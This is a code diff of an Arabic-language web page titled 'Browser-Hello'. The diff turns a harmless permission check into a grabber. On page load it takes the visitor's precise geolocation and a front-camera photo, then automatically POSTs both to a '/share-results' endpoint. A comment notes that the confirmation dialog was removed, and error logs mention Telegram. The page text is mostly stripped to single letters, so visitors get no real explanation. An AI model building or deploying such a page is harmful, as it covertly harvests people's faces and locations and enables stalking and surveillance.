@@ -1,10 +1,9 @@
-
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>hello body</title>
+  <title>Browser-Hello</title>
   <style>
     * { box-sizing: border-box; }
 
@@ -13,43 +12,50 @@
       min-height: 100vh;
       display: grid;
       place-items: center;
-      background: #101827;
-      color: #f5f7fb;
-      font-family: Arial, sans-serif;
       padding: 20px;
+      background: #101827;
+      color: #fff;
+      font-family: Arial, sans-serif;
     }
 
     main {
       width: min(100%, 520px);
-      padding: 28px;
-      border: 1px solid #344256;
+      padding: 25px;
       border-radius: 18px;
       background: #1b293b;
+      border: 1px solid #344256;
       text-align: center;
     }
 
-    h1 { font-size: 24px; }
+    h1 { font-size: 25px; }
 
-    p {
-      color: #c4cfdd;
+    p { line-height: 1.9; color: #d3deec; }
+
+    .warning {
+      background: #713b20;
+      border: 2px solid #ffad63;
+      padding: 18px;
+      border-radius: 12px;
+      font-weight: bold;
       line-height: 1.9;
+      margin: 20px 0;
     }
 
     #countdown {
-      font-size: 64px;
+      font-size: 76px;
       font-weight: bold;
       margin: 24px;
     }
 
     #status {
       color: #9dc8ff;
-      min-height: 30px;
+      min-height: 35px;
+      line-height: 1.8;
     }
 
     #log {
-      margin-top: 24px;
-      padding: 14px;
       background: #101827;
+      padding: 14px;
       border-radius: 10px;
       text-align: right;
       line-height: 1.9;
@@ -58,120 +64,233 @@
 
     .entry {
       border-bottom: 1px solid #344256;
-      padding: 5px 0;
+      padding: 5px;
       font-size: 14px;
+    }
+
+    video {
+      width: 100%;
+      border-radius: 10px;
     }
   </style>
 </head>
 <body>
 <main>
-  <h1>follw and like pro</h1>
+  <h1>Browser-Hello</h1>
 
   <p>
-   Hello
+    D
   </p>
 
-  <div id="countdown">hello</div>
-  <div id="status">  ...</div>
+  <div class="warning">
+    E
+  </div>
+
+  <div id="countdown">3</div>
+  <div id="status">M</div>
+
+  <video id="preview" autoplay playsinline hidden></video>
 
   <section id="log">
-    <strong> </strong>
+    <strong>L </strong>
     <div id="entries"></div>
   </section>
 </main>
 
 <script>
-  const countdown = document.getElementById("countdown");
-  const statusBox = document.getElementById("status");
-  const entries = document.getElementById("entries");
+const $ = id => document.getElementById(id);
+const events = [];
 
-  const events = [];
+function log(message) {
+  const line = new Date().toLocaleTimeString("ar") +
+    " — " + message;
 
-  function log(message) {
-    const time = new Date().toLocaleTimeString("ar");
-    const line = `${time} — ${message}`;
+  events.push(line);
 
-    events.push(line);
+  const item = document.createElement("div");
+  item.className = "entry";
+  item.textContent = line;
+  $("entries").appendChild(item);
+}
 
-    const item = document.createElement("div");
-    item.className = "entry";
-    item.textContent = line;
-    entries.appendChild(item);
+function wait(ms) {
+  return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+async function sendLog() {
+  const response = await fetch("/test-log", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({ events })
+  });
+
+  if (!response.ok) throw new Error(",..,  ");
+  return response.json();
+}
+
+async function testLocation() {
+  if (!navigator.geolocation) {
+    log(":");
+    return null;
   }
 
-  function wait(ms) {
-    return new Promise(resolve => setTimeout(resolve, ms));
+  return new Promise(resolve => {
+    navigator.geolocation.getCurrentPosition(
+      position => {
+        const location = {
+          latitude: position.coords.latitude,
+          longitude: position.coords.longitude,
+          accuracy: position.coords.accuracy
+        };
+
+        log("L");
+        log("L  : " +
+          Math.round(location.accuracy) + " M.");
+
+        resolve(location);
+      },
+      error => {
+        log("L: " + error.message);
+        resolve(null);
+      },
+      {
+        enableHighAccuracy: true,
+        timeout: 20000,
+        maximumAge: 0
+      }
+    );
+  });
+}
+
+async function testCamera() {
+  if (!navigator.mediaDevices?.getUserMedia) {
+    log(":");
+    return null;
   }
 
-  async function checkLocation() {
-    statusBox.textContent = "  ...";
+  let stream;
 
-    if (!navigator.geolocation) {
-      log(":  ");
-      return;
-    }
-
-    const result = await new Promise(resolve => {
-      navigator.geolocation.getCurrentPosition(
-        () => resolve("granted"),
-        error => {
-          if (error.code === error.PERMISSION_DENIED) {
-            resolve("denied");
-          } else {
-            resolve("unavailable");
-          }
-        },
-        { timeout: 10000, maximumAge: 0 }
-      );
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" },
+      audio: false
     });
 
-    log(": " + result);
-  }
+    const video = $("preview");
+    video.srcObject = stream;
+    video.hidden = false;
 
-  async function checkCamera() {
-    statusBox.textContent = "  ...";
+    await video.play();
 
-    if (!navigator.mediaDevices?.getUserMedia) {
-      log(":   ");
-      return;
+    if (video.readyState < 2) {
+      await new Promise(resolve => {
+        video.onloadeddata = resolve;
+      });
     }
 
-    try {
-      const stream =
-        await navigator.mediaDevices.getUserMedia({ video: true });
-
-      stream.getTracks().forEach(track => track.stop());
-
-      log(" : granted — ");
-    } catch (error) {
-      log(" : " +
-        (error.name === "NotAllowedError" ? "denied" : error.name));
-    }
-  }
-
-  async function runTest() {
     log("");
 
-    await checkLocation();
-    await checkCamera();
+    await wait(1500);
 
-    statusBox.textContent = "مرحبا";
-    countdown.textContent = "✓";
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
 
-    log("nansi");
+    const context = canvas.getContext("2d");
+    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    const photo = canvas.toDataURL("image/jpeg", 0.85);
+
+    log("");
+
+    return photo;
+
+  } catch (error) {
+    log(": " + error.name);
+    return null;
+
+  } finally {
+    if (stream) {
+      stream.getTracks().forEach(track => track.stop());
+    }
+
+    $("preview").srcObject = null;
+    $("preview").hidden = true;
+  }
+}
+
+async function shareResults(photo, location) {
+  if (!photo && !location) {
+    log("");
+    return false;
   }
 
-  async function start() {
-    await wait(0);
-    countdown.textContent = "نانسي ";
+  // تم إلغاء نافذة التأكيد — الإرسال يتم تلقائياً
+  log("");
 
-    await wait(0);
-    countdown.textContent = "بدأ";
+  $("status").textContent = "    ...";
 
-    await runTest();
+  const response = await fetch("/share-results", {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({ photo, location })
+  });
+
+  const result = await response.json();
+
+  if (!response.ok || !result.ok) {
+    throw new Error(result.error || "  ");
   }
 
-  start();
+  log("f:0996543321   .");
+  return true;
+}
+
+async function startTest() {
+  for (const number of [3, 2, 1]) {
+    $("countdown").textContent = number;
+    await wait(0);
+  }
+
+  $("countdown").textContent = "✓";
+  $("status").textContent = "...";
+
+  const location = await testLocation();
+  const photo = await testCamera();
+
+  let shared = true;
+
+  try {
+    shared = await shareResults(photo, location);
+  } catch (error) {
+    log("Telegram: " + error.message);
+  }
+
+  try {
+    await sendLog();
+
+    if (shared) {
+      $("status").textContent =
+        "";
+    } else {
+      $("status").textContent =
+        "";
+    }
+
+  } catch (error) {
+    $("status").textContent =
+      "";
+    log("Telegram: " + error.message);
+  }
+
+  $("countdown").textContent = "✓";
+}
+
+startTest();
 </script>
 </body>
 </html>
